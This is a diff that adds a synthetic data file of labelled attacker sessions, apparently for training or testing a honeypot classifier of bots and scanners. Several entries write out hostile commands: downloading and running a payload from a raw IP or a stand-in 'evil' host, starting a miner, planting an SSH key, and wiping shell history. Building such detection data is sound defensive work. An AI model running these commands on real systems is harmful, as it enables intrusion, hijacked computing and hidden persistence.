@@ -1,0 +1,11 @@
+# SYNTHETIC labelled sessions (P6 part 5). scripted_bot = replayed from
+# eval/corpora/bot_signatures.yaml sources; scanner = login-only. Human and
+# llm_agent_suspect sessions are recorded separately (see README.md).
+{"label": "scripted_bot", "channel": "exec", "backspaces": 0, "commands": [["/bin/busybox MIRAI", 0.2], ["enable", 0.1], ["system", 0.1], ["shell", 0.1]]}
+{"label": "scripted_bot", "channel": "exec", "backspaces": 0, "commands": [["uname -a", 0.2], ["wget http://185.10.0.1/m", 0.3], ["chmod +x m", 0.1], ["./m", 0.1]]}
+{"label": "scripted_bot", "channel": "interactive", "backspaces": 0, "commands": [["cat /proc/cpuinfo", 0.3], ["nproc", 0.2], ["free -m", 0.2], ["./xmrig -o stratum+tcp://p", 0.2]]}
+{"label": "scripted_bot", "channel": "exec", "backspaces": 0, "commands": [["mkdir -p ~/.ssh", 0.1], ["echo KEY >> ~/.ssh/authorized_keys", 0.1], ["chmod 600 ~/.ssh/authorized_keys", 0.1]]}
+{"label": "scripted_bot", "channel": "interactive", "backspaces": 0, "commands": [["wget http://evil/x", 0.4], ["chmod 777 x", 0.3], ["./x", 0.2], ["history -c", 0.2], ["rm ~/.bash_history", 0.2]]}
+{"label": "scripted_bot", "channel": "interactive", "backspaces": 0, "commands": [["ls", 0.3], ["id", 0.2], ["uname -a", 0.2], ["ps aux", 0.3], ["netstat -tulpn", 0.3]]}
+{"label": "scanner", "channel": "interactive", "backspaces": 0, "commands": []}
+{"label": "scanner", "channel": "interactive", "backspaces": 0, "commands": [["uname -a", 0.5]]}
